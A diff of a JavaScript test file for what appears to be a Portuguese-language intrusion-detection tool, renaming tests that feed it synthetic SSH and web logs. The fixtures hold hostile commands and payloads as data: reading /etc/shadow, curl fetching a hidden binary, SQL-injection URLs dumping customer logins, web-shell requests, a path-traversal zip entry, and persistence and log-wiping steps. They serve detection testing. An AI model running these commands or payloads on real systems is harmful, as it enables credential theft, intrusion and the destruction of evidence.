@@ -6,7 +6,7 @@ import { join } from 'node:path';
 import { gzipSync, crc32 } from 'node:zlib';
 
 /**
- * Logs do sexto juri: chave SSH roubada que apaga o proprio IP do log, zip do
+ * Sessao por chave, zip do /var/log e contencao: chave SSH roubada que apaga o proprio IP do log, zip do
  * /var/log com secure/journal.json/.gz (e barra invertida do PowerShell), sed
  * que ENDURECE o sshd, admin enquadrado por sessao ambigua, rotina de site
  * (busca com SQL, download de ferramenta, plugin do dono), web shell em /media,
@@ -17,8 +17,8 @@ const an = await import('../src/pipeline/analysis.js');
 const { classifyCommand, backupName } = await import('../src/security/normalize.js');
 
 async function analyzeFiles(files) {
-  const dir = await mkdtemp(join(tmpdir(), 'sentinela-juri6-'));
-  const a = an.create({ name: 'juri6', origin: 'upload' });
+  const dir = await mkdtemp(join(tmpdir(), 'sentinela-teste-'));
+  const a = an.create({ name: 'sessao-chave', origin: 'upload' });
   for (const [name, content] of files) {
     const p = join(dir, name);
     await writeFile(p, content);
@@ -46,7 +46,7 @@ const KEY_LOGIN = (t, pid, user, ip) => [
 
 // ─────────── 1. chave roubada: o que admin nao faz tira o teto da sessao ───────────
 
-test('juri 6: login por chave que le o shadow, baixa binario oculto e apaga o PROPRIO IP do auth.log e invasao, nao rotina', async () => {
+test('login por chave que le o shadow, baixa binario oculto e apaga o PROPRIO IP do auth.log e invasao, nao rotina', async () => {
   const o = await analyze('auth.log', [
     ...KEY_LOGIN('03:10:00', 3101, 'deploy', '203.0.113.77'),
     SUDO('03:10:20', 'deploy', '/usr/bin/cat /etc/shadow'),
@@ -67,7 +67,7 @@ test('juri 6: login por chave que le o shadow, baixa binario oculto e apaga o PR
   assert.equal(actor(o, '203.0.113.77').role, 'invasor');
 });
 
-test('juri 6: so ler o shadow e logo baixar, ou so deixar binario escondido em /tmp, tambem tira o teto (caso alto, IP invasor)', async () => {
+test('so ler o shadow e logo baixar, ou so deixar binario escondido em /tmp, tambem tira o teto (caso alto, IP invasor)', async () => {
   const shadow = await analyze('auth.log', [...KEY_LOGIN('03:10:00', 3101, 'deploy', '203.0.113.78'), SUDO('03:10:20', 'deploy', '/usr/bin/cat /etc/shadow'), SUDO('03:10:30', 'deploy', '/usr/bin/curl -s http://203.0.113.9/k -o /tmp/k')]);
   assert.equal(alert(shadow, 'ferramenta-baixada').severity, 'alta');
   assert.equal(shadow.assessment.verdict, 'incidente_confirmado');
@@ -78,7 +78,7 @@ test('juri 6: so ler o shadow e logo baixar, ou so deixar binario escondido em /
   assert.equal(actor(hidden, '203.0.113.79').role, 'invasor');
 });
 
-test('juri 6: rotina de admin por chave (apt, restart, config, conta nova, exporter em /tmp) continua com teto, sem caso', async () => {
+test('rotina de admin por chave (apt, restart, config, conta nova, exporter em /tmp) continua com teto, sem caso', async () => {
   const o = await analyze('auth.log', [
     ...KEY_LOGIN('09:02:11', 2101, 'ana', '198.51.100.20'),
     SUDO('09:03:00', 'ana', '/usr/bin/apt-get upgrade -y'),
@@ -141,7 +141,7 @@ function storedZip(entries) {
 const BRUTE = (ip, n, t0 = 10) => Array.from({ length: n }, (_, i) => `Nov 28 06:20:${String(t0 + i).padStart(2, '0')} srv-01 sshd[${8100 + i}]: Failed password for deploy from ${ip} port ${5000 + i} ssh2`);
 const ACCEPT = (ip, t = '06:20:41') => `Nov 28 ${t} srv-01 sshd[8199]: Accepted password for deploy from ${ip} port 5099 ssh2`;
 
-test('juri 6: zip do PowerShell (var\\log\\...) com secure sem extensao, journal.json e auth.log.2.gz: tudo lido, o resto listado nas lacunas', async () => {
+test('zip do PowerShell (var\\log\\...) com secure sem extensao, journal.json e auth.log.2.gz: tudo lido, o resto listado nas lacunas', async () => {
   const journal = JSON.stringify({ __REALTIME_TIMESTAMP: String(Date.UTC(2026, 10, 28, 7, 0, 0) * 1000), _HOSTNAME: 'srv-01', SYSLOG_IDENTIFIER: 'sshd', _COMM: 'sshd', _PID: '7001', _UID: '0', MESSAGE: 'Failed password for root from 203.0.113.141 port 40000 ssh2' });
   const zip = storedZip([
     ['var\\log\\auth.log', 'Nov 28 08:00:00 srv-01 systemd[1]: Started Daily apt download activities.\n'],
@@ -163,7 +163,7 @@ test('juri 6: zip do PowerShell (var\\log\\...) com secure sem extensao, journal
   assert.match(gap, /2 arquivo\(s\).*var\/log\/wtmp.*var\/log\/backup\.tar\.gz/);
 });
 
-test('juri 6: zip com caminho que sai da pasta e recusado em portugues; .gz enviado direto e descompactado', async () => {
+test('zip com caminho que sai da pasta e recusado em portugues; .gz enviado direto e descompactado', async () => {
   const bad = storedZip([['..\\..\\etc\\cron.d\\x', 'x'], ['auth.log', 'Nov 28 08:00:00 srv-01 systemd[1]: ok\n']]);
   const { archives } = await analyzeFiles([['ruim.zip', bad], ['outro.log', 'Nov 28 08:00:00 srv-01 systemd[1]: ok\n']]);
   assert.match(archives[0].error, /^zip inválido ou recusado: entrada com caminho perigoso recusada: \.\.\/\.\.\/etc\/cron\.d\/x$/);
@@ -177,7 +177,7 @@ test('juri 6: zip com caminho que sai da pasta e recusado em portugues; .gz envi
 
 // ─────────── 3. endurecer o sshd nao e enfraquecer ───────────
 
-test('juri 6: sshd_config — so alerta quando o valor ESCRITO e yes', async () => {
+test('sshd_config — so alerta quando o valor ESCRITO e yes', async () => {
   const W = (c) => classifyCommand(c)?.type === 'defense.sshd_weakened';
   assert.equal(W('/usr/bin/sed -i s/^#\\?PasswordAuthentication yes/PasswordAuthentication no/ /etc/ssh/sshd_config'), false);
   assert.equal(W("sed -i 's/PermitRootLogin yes/PermitRootLogin prohibit-password/' /etc/ssh/sshd_config"), false);
@@ -199,7 +199,7 @@ test('juri 6: sshd_config — so alerta quando o valor ESCRITO e yes', async () 
 
 // ─────────── 4. admin enquadrado por sessao ambigua ───────────
 
-test('juri 6: invasor deixa a sessao de deploy aberta e o admin entra por chave como deploy: o IP do escritorio fica suspeito, sem bloqueio', async () => {
+test('invasor deixa a sessao de deploy aberta e o admin entra por chave como deploy: o IP do escritorio fica suspeito, sem bloqueio', async () => {
   const o = await analyze('auth.log', [
     ...BRUTE('203.0.113.90', 20).map((l) => l.replace('06:20:', '02:10:')),
     'Nov 28 02:10:41 srv-01 sshd[9199]: Accepted password for deploy from 203.0.113.90 port 5099 ssh2',
@@ -225,7 +225,7 @@ test('juri 6: invasor deixa a sessao de deploy aberta e o admin entra por chave 
 const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/130.0 Safari/537.36';
 const W = (ip, t, req, st, bytes) => `${ip} - - [28/Nov/2026:${t} +0000] "${req} HTTP/1.1" ${st} ${bytes} "-" "${UA}"`;
 
-test('juri 6: busca com UNION SELECT, download de ferramenta e plugin instalado pelo dono nao abrem caso', async () => {
+test('busca com UNION SELECT, download de ferramenta e plugin instalado pelo dono nao abrem caso', async () => {
   const OWNER = '198.51.100.20';
   const o = await analyze('access.log', [
     W(OWNER, '09:00:01', 'GET /wp-login.php', 200, 4120),
@@ -252,7 +252,7 @@ test('juri 6: busca com UNION SELECT, download de ferramenta e plugin instalado 
   assert.notEqual(o.assessment.verdict, 'incidente_confirmado');
 });
 
-test('juri 6: SQLi de verdade no ?q= com resposta de megabytes continua critica; dump de verdade continua exfiltracao', async () => {
+test('SQLi de verdade no ?q= com resposta de megabytes continua critica; dump de verdade continua exfiltracao', async () => {
   const o = await analyze('access.log', [W('203.0.113.130', '10:00:00', "GET /busca?q=x%27%20UNION%20SELECT%20login,senha%20FROM%20clientes--", 200, 2_400_000)]);
   assert.equal(alert(o, 'web-exploracao-com-sucesso').severity, 'critica');
   for (const n of ['backup.sql.gz', 'db_dump.tar.gz', 'loja.sql', 'site-backup.zip', 'backup-2026-11-24.tar.gz', 'backup_2026.11.24.zip']) assert.equal(backupName(n), true, n);
@@ -261,7 +261,7 @@ test('juri 6: SQLi de verdade no ?q= com resposta de megabytes continua critica;
 
 // ─────────── 6. web shell em pasta de midia ───────────
 
-test('juri 6: foto do perfil que vira .phtml em /media recebendo ?x=id e ?x=cat /etc/shadow e web shell provado', async () => {
+test('foto do perfil que vira .phtml em /media recebendo ?x=id e ?x=cat /etc/shadow e web shell provado', async () => {
   const ip = '203.0.113.123';
   const o = await analyze('access.log', [
     W(ip, '10:09:00', 'POST /perfil/foto', 200, 312),
@@ -278,7 +278,7 @@ test('juri 6: foto do perfil que vira .phtml em /media recebendo ?x=id e ?x=cat 
 
 // ─────────── 7. persistencia e anti-forense ───────────
 
-test('juri 6: SUID no bash copiado, servico novo do systemd, ld.so.preload, rm do log, rsyslog parado e historico em /dev/null', async () => {
+test('SUID no bash copiado, servico novo do systemd, ld.so.preload, rm do log, rsyslog parado e historico em /dev/null', async () => {
   const o = await analyze('auth.log', [
     ...KEY_LOGIN('03:10:00', 3101, 'deploy', '203.0.113.77'),
     SUDO('03:10:30', 'deploy', '/bin/cp /bin/bash /var/tmp/.font-cache'),
@@ -313,7 +313,7 @@ test('juri 6: SUID no bash copiado, servico novo do systemd, ld.so.preload, rm d
 
 // ─────────── 8 e 9. IP do dump do banco e invasor; ataques web no funil ───────────
 
-test('juri 6: IP que tirou o banco por SQLi (caso critico) e invasor, nao ruido; o funil conta os ataques web a parte', async () => {
+test('IP que tirou o banco por SQLi (caso critico) e invasor, nao ruido; o funil conta os ataques web a parte', async () => {
   const o = await analyze('access.log', [
     W('203.0.113.120', '10:00:01', 'GET /produto.php?id=7', 200, 5120),
     W('203.0.113.120', '10:00:09', 'GET /produto.php?id=7%27%20UNION%20SELECT%20login,senha_hash,email,4,5%20FROM%20clientes--%20-', 200, 1843302),
